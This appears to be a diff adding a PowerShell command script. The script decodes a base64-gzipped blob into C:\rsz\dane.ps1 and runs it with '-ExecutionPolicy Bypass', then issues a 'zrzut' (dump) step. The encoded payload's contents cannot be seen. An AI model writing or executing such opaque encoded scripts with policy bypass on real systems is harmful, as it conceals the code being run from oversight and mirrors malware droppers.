@@ -1,0 +1,7 @@
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rsz\dane.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICG58N2sCA2RhbmUyLnBzMQCNU8FO20AQvfsrRpZb2wJbDghoQTmkpFGREESEFrVJBGt7ApvYu9Z6XQiUC2rFNyA+o7cWqYcm39Nf6NhQGhBSu4eVNfvezLw341/ff1ivlZKqEWkuRVvhABWKCOt2R8vMNgaFqF6g5VjZvCXcM7DC+hYee9vhECMN4Vhjtw+WWANnJrzDRCxTWHH9LTzRrwiUO1borkF3Y9tvckUYqcb91dV1hUzjfcRxOlnCtddm+giszHXhE2wX2tsqkuSW3OIJEm9PcY2NJLlLTb2FLpwblq7bzdVeU0KmTlFwzDndjIRIKhQdOVYOXIDdSMIitefttpJDHGnbPTOgBaale1beO42Hk6uII0y+TK6m19Ob6bfJ5fTzz6/TC3+YHZqwGJSnNkPJilyPfX2iTQhmwj6F2XHVggm1WcJCUHvZ22MjFg0RBIshldRw2lMsk0pDdyQzzvrwHBTmp5qBU3P9WEYnJqyUtR9nar/t7L4HDqS4d+KHXJiwvLS0uGz80/DZLBGbXow4plDJMWfNN6Dm+6SbQs/g7G/1WMlQYI+GNgJr/9YBpxYEc9Z+OY+nRrZLG/GnbCZDxcTYz+KBOW9rhdPryaVNe9JB7a1LoVFo8DaJqFhSLcUTRPA6xGQpfJAC/Y2YOHzAUYH3jiUFgtktH3YJn9N69w/UgSgDG3F90TTOjVstQyQelDpu7VuqZhwsGv9jYLOY3jzyi+yqLTxwqwL1BjxJS6fS0UcTFoK7U64urwfGYcTBIsU7GBUqR/BaUkVIafJyK1qUeIulFG5iHqGIuTi8K2Hxubm1Mm/VHv2xuzzFejemVjV99W0a8LIXLHlBza5wmyzX1UQqoPMQuUKwEun6jTh+I6kVx+LuPa8RRZjnT1R4cccjOc7TUlx/XRZCG78BA+LdqnoEAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rsz\dane.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rsz\dane.ps1').Length
+XX
+limit 200
+psu powershell -NoProfile -ExecutionPolicy Bypass -File C:\rsz\dane.ps1
+zrzut
